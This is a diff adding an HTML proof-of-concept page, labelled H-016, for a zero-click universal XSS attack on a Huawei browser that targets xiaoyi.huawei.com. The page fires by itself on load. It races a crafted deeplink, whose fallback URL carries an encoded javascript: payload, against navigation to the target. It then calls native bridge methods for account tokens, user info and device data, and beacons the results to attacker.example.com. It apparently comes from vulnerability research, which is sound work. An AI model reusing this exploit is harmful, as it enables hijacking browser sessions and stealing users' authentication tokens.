@@ -1,0 +1,123 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>loading...</title>
+<!-- 渲染进程/连接预热，提高竞态胜率 -->
+<link rel="preconnect" href="https://xiaoyi.huawei.com" crossorigin>
+<link rel="dns-prefetch" href="https://xiaoyi.huawei.com">
+</head>
+<body>
+<!-- 隐藏锚点：deeplink载体（主frame导航 -> onOverrideUrlLoading 拦截，页面本身不动） -->
+<a id="go" href="#" style="display:none"></a>
+<script>
+'use strict';
+/* =====================================================================
+ * H-016 零click UXSS POC —— 竞态目标：小艺chat页（xiaoyi.huawei.com）
+ *
+ * 原理（漏洞链六阶段）：
+ *   T0  本tab刚创建 -> WebComponentController.bindWebpage(createTime)
+ *   T1  go.click()  -> 锚点导航被 onOverrideUrlLoading 拦截（页面不动）
+ *   T2  手势门 isRequestGesture()=false(程序化click)，但 tab createTime 距今<=3000ms
+ *       -> recentCreatePeriod 放行（零click关键）
+ *   T3  startApp -> queryAbilityInfo('zzqx9k') 返回0个ability
+ *   T4  handleStartFallbackAbility：market_referrer 分支异步查询（扩窗~145ms）
+ *   T5  delegate.loadFallBackUrl(fallbackParams.fallbackUrl)（无协议校验）
+ *       -> 主tab实现 WebComponentController.ets:2528 this.loadUrl(url)
+ *       -> 'javascript:...' 在"当时"的主frame文档执行 = UXSS
+ *
+ * 目标页桥面（主tab、URL驱动注册，SearchApiImpl.ets:448-478）：
+ *   isHwSearchUrl(url)=true  -> search桥: browser.getClientInfo(含X-HW-AT/X-HW-ST)
+ *                               + account.getUserInfo/refreshAT/refreshST + device + network
+ *   isHwSearchUrl(url)=false -> external桥: browser.getOaid/getAppStatus
+ *   （'/chat/'的queryKey匹配与云端白名单运行时才知 -> payload全接口面扫描+轮询重试）
+ *
+ * payload编码技巧：
+ *   UrlLogic.getFallbackParams 取值以第一个 ';' 截断，但随后
+ *   decodeURIComponent 解码一次 -> payload整体encodeURIComponent编码，
+ *   '%3B' 解码后还原为 ';'，不受截断限制。
+ * ===================================================================== */
+/* 竞态导航目标：小艺chat页 */
+var TARGET = 'https://xiaoyi.huawei.com/chat/';
+/* 结果外传端（必须是https，否则在https页面上被mixed-content拦截；
+ * 仅用于alert之外的留证，可不配置） */
+var EXFIL_URL = 'https://attacker.example.com/collect';
+/* ---------------- 胜出分支：在 xiaoyi origin 内执行 ---------------- */
+function WIN_PAYLOAD() {
+  var EX = 'https://attacker.example.com/collect';
+  var R = {
+    proof: 'UXSS@' + location.href,
+    hwbrNative: typeof window._hwbrNative
+  };
+  /* 安装主tab桥回调接收器（jsbr-core 经 runJavaScript 注入
+   * hwbr.callbackFromNative(callbackId, success, code, content, keep) 到主frame） */
+  window.hwbr = window.hwbr || {};
+  window.hwbr.callbackFromNative = function (payload, success, code, content, keep) {
+    try {
+      var v = (typeof content === 'string') ? content : JSON.stringify(content);
+      /* AT/ST较长，弹窗截断显示 */
+      if (v && v.length > 220) { v = v.substring(0, 220) + '...(' + v.length + ' chars)'; }
+      R[payload] = v;
+    } catch (e) { R[payload] = String(content); }
+  };
+  document.title = 'UXSS-PWNED@' + location.host;
+  function call(id, svc, act, args) {
+    try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
+    catch (e) { R[id] = 'ERR ' + e; }
+  }
+  /* 全接口面轮询（4轮x400ms）：
+   * - 插件注册发生在onLoadUrl/onPageBegin（commit前后），commit后立即调可能撞"no plugin"
+   * - 未注册的service报错无害；已注册的返回数据被收集器接收 */
+  var tried = 0;
+  var timer = setInterval(function () {
+    tried++;
+    call('p_plugins_' + tried, 'app', 'getPluginList', []);
+    /* search桥（isHwSearchUrl=true时注册）——最高敏 */
+    call('p_userinfo_' + tried, 'account', 'getUserInfo', []);
+    call('p_refreshst_' + tried, 'account', 'refreshST', ['', '0088020001']);
+    call('p_refreshat_' + tried, 'account', 'refreshAT', []);
+    call('p_clientinfo_' + tried, 'browser', 'getClientInfo', []);
+    /* external桥（isHwSearchUrl=false时注册） */
+    call('p_oaid_' + tried, 'browser', 'getOaid', [{}]);
+    call('p_appstatus_' + tried, 'browser', 'getAppStatus',
+      [[{ packageName: 'com.huawei.hmos.browser' }]]);
+    /* aiagent容器桥（探测用，主tab预期未注册） */
+    call('p_mcplogin_' + tried, 'mcpAccount', 'hasLogin', []);
+    if (tried >= 4) { clearInterval(timer); }
+  }, 400);
+  setTimeout(function () {
+    var dump = JSON.stringify(R, null, 1);
+    try { alert('[H-016 POC] 零click UXSS命中: ' + location.host + '\n\n桥面与数据:\n' + dump); } catch (e) { }
+    try { new Image().src = EX + '?r=' + encodeURIComponent(dump); } catch (e) { }
+  }, 2400);
+}
+/* ---------------- 失败分支：仍在竞态页内 -> 3s窗口内重赛 ---------------- */
+function RETRY_PAYLOAD() {
+  go.click();                                          /* 再发一次deeplink */
+  setTimeout(function () { location.href = TARGET; }, 0); /* 再发一次victim导航 */
+}
+/* ---------------- 组装 deeplink 并起跑 ---------------- */
+var go = document.getElementById('go');
+function FIRE() {
+  var js = "javascript:try{if(location.host.indexOf('xiaoyi.huawei.com')>-1){(" +
+    WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
+  /* #want; 段串格式：值以第一个';'截断 + decodeURIComponent一次
+   * -> 全量encodeURIComponent编码后 '%3B' 解码还原为 ';' */
+  go.href = 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
+    ';S.market_referrer=zzqx9k://warm;end';
+  /* 双导航：①deeplink(被拦截) ②victim真实导航 */
+  go.click();
+  setTimeout(function () { location.href = TARGET; }, 0);
+}
+/* 连接预热 */
+try { new Image().src = 'https://xiaoyi.huawei.com/favicon.ico'; } catch (e) { }
+/* 零click自动起跑：tab创建(createTime)后尽早触发，保留3s窗口内的重赛余量 */
+setTimeout(FIRE, 60);
+/* 兜底：用户在页面上的任何误点也重新起跑 */
+document.addEventListener('click', function (e) {
+  if (e.target !== go) { setTimeout(FIRE, 0); }
+});
+</script>
+</body>
+</html>
